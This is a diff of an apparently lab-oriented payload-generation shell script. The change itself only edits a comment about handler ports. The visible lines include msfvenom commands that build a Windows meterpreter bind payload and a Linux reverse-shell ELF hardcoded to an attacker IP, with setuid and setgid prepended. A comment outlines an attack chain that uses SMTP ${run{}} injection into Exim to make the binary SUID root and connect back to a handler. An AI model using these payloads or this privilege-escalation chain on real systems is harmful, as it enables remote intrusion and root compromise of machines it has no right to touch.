@@ -17,8 +17,7 @@ msfvenom -p windows/meterpreter/bind_tcp LPORT=4444 -f exe -o "$PAYLOAD_DIR/wind
 # downloads this to the target, SMTP-injects ${run{}} to make it SUID root,
 # then executes it -- it connects back to a multi/handler on the attacker
 # (see privesc_exim_deliver_message). LHOST is hardcoded to the lab's attacker
-# IP; LPORT 8183 avoids collisions with the apport (8181) and windscribe (8182)
-# reverse handlers.
+# IP; LPORT 8183 avoids collisions with the windscribe (8182) reverse handler.
 msfvenom -p linux/x64/shell_reverse_tcp LHOST=192.168.0.100 LPORT=8183 PrependSetuid=true PrependSetgid=true -f elf -o "$PAYLOAD_DIR/linux_x64_reverse_shell_8183.elf"
 
 # --- Reboot-persistent services via systemd --------------------------------
